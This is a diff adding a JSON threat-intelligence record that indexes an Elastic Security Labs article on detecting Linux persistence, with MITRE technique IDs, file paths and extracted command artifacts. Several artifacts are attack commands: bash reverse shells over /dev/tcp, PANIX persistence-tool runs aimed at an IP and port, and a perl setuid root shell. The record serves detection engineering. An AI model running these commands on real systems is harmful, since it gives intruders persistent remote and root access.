@@ -1,0 +1,204 @@
+{
+ "id": "2024-08-30-elastic-labs-linux-detection-engineering-a-sequel-on-persistence-mechanisms",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Linux Detection Engineering - A Sequel on Persistence Mechanisms",
+ "url": "https://www.elastic.co/security-labs/threat-command/sequel-on-persistence-mechanisms",
+ "published": "2024-08-30",
+ "summary": "In this final part of this Linux persistence series, we'll continue exploring persistence mechanisms on Linux systems, focusing on more advanced techniques and how to detect them.",
+ "techniques": [
+  "T1037",
+  "T1037.004",
+  "T1546",
+  "T1546.016",
+  "T1548",
+  "T1554"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/init.d",
+   "section": "T1037 - boot or logon initialization scripts: System V init"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/rc0.d",
+   "section": "T1037 - boot or logon initialization scripts: System V init"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/rc1.d",
+   "section": "T1037 - boot or logon initialization scripts: System V init"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"Starting malicious-sysv-script\"",
+   "program": "echo",
+   "section": "T1037 - boot or logon initialization scripts: System V init"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "nohup setsid bash -c 'bash -i >& /dev/tcp/$ip/$port 0>&1'",
+   "program": "nohup",
+   "section": "T1037 - boot or logon initialization scripts: System V init"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --initd --default --ip 192.168.1.1 --port 2006",
+   "program": "sudo",
+   "section": "Persistence through T1037 - System V init"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/init.d/ssh-procps",
+   "section": "Persistence through T1037 - System V init"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "systemctl daemon-reload",
+   "program": "systemctl",
+   "section": "Persistence through T1037 - System V init"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/rc.local",
+   "section": "T1037.004 - boot or logon initialization scripts: run control (RC) scripts"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/rc.common",
+   "section": "T1037.004 - boot or logon initialization scripts: run control (RC) scripts"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/rc.d/rc.local",
+   "section": "T1037.004 - boot or logon initialization scripts: run control (RC) scripts"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "/bin/bash -c 'sh -i >& /dev/tcp/$ip/$port 0>&1'",
+   "program": "bash",
+   "section": "T1037.004 - boot or logon initialization scripts: run control (RC) scripts"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --rc-local --default --ip 192.168.1.1 --port 2007",
+   "program": "sudo",
+   "section": "Persistence through T1037.004 - run control (RC) scripts"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --motd --default --ip 192.168.1.1 --port 2008",
+   "program": "sudo",
+   "section": "Persistence through T1037 - message of the day (MOTD)"
+  },
+  {
+   "kind": "file",
+   "platform": "linux",
+   "raw": "/etc/udev/rules.d",
+   "section": "T1546 - event triggered execution: udev"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo udevadm control --reload-rules",
+   "program": "sudo",
+   "section": "T1546 - event triggered execution: udev"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo udevadm trigger -v",
+   "program": "sudo",
+   "section": "T1546 - event triggered execution: udev"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --udev --default --ip 192.168.1.1 --port 2009 --at",
+   "program": "sudo",
+   "section": "Persistence through T1546 - udev"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --package-manager --ip 192.168.1.1 --port 2012 --apt",
+   "program": "sudo",
+   "section": "Persistence through T1546.016 - installer packages (APT)"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --package-manager --ip 192.168.1.1 --port 2012 --yum",
+   "program": "sudo",
+   "section": "Persistence through T1546.016 - Installer Packages (YUM)"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --package-manager --ip 192.168.1.1 --port 2013 --dnf",
+   "program": "sudo",
+   "section": "Persistence through T1546.016 - installer packages (DNF)"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"pre-commit: About to create a new commit...\"",
+   "program": "echo",
+   "truncated": true,
+   "section": "T1546 - event triggered execution: Git hooks"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"pre-commit: About to create the first commit...\"",
+   "program": "echo",
+   "truncated": true,
+   "section": "T1546 - event triggered execution: Git hooks"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "git commit -m \"backdoored!\"",
+   "program": "git",
+   "section": "Persistence through T1546 - Git"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --cap --default",
+   "program": "sudo",
+   "section": "Persistence through T1548 - process capabilities"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "/usr/bin/perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec \"/bin/sh\";'",
+   "program": "perl",
+   "section": "Persistence through T1548 - process capabilities"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "sudo ./panix.sh --system-binary --default --ip 192.168.1.1 --port 2016",
+   "program": "sudo",
+   "section": "Persistence through T1554 - hijacking system binaries"
+  }
+ ]
+}
